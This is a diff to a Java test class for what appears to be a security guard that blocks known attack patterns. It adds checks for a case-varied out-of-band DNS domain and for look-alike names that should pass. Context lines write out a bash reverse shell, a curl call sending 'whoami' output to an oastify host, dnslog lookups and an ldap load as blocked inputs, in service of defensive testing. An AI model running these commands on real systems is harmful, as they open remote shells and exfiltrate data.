@@ -1491,6 +1491,7 @@ class JudgeTest {
       start("sh", "-c", "bash -i >& /dev/tcp/10.0.0.1/9 0>&1").isBlocked(Choice.KNOWN_ATTACK);
       start("nslookup", "abc123.dnslog.cn").isBlocked(Choice.KNOWN_ATTACK);
       resolve("abc123.dnslog.cn").isBlocked(Choice.KNOWN_ATTACK);
+      resolve("Abc123.DNSLOG.cn.").isBlocked(Choice.KNOWN_ATTACK);
       start("sh", "-c", "curl http://x7.oastify.com/$(whoami)").isBlocked(Choice.KNOWN_ATTACK);
       connect("http://abc123.dnslog.cn/").isBlocked(Choice.KNOWN_ATTACK);
       load("ldap://c1.oast.fun/a").isBlocked(Choice.KNOWN_ATTACK);
@@ -1509,6 +1510,7 @@ class JudgeTest {
       start("sh", "-c", "(echo > /dev/tcp/localhost/8080) >/dev/null 2>&1").isAllowed();
       connect("http://10.0.0.1.nip.io/").isAllowed();
       connect("https://blog.example/dnslog.cn").isAllowed();
+      for (String name : new String[] {"dnslog.cn.example.org", "eyes.sh-tools.example.org", "my_eyes.sh", "dnslogXcn"}) resolve(name).isAllowed();
       database("jdbc:mysql://db/x?autoDeserialize=true").isAllowed();
       database("jdbc:h2:mem:test;INIT=RUNSCRIPT FROM 'classpath:schema.sql'").isAllowed();
       sql("RUNSCRIPT FROM 'classpath:schema.sql'").isAllowed();
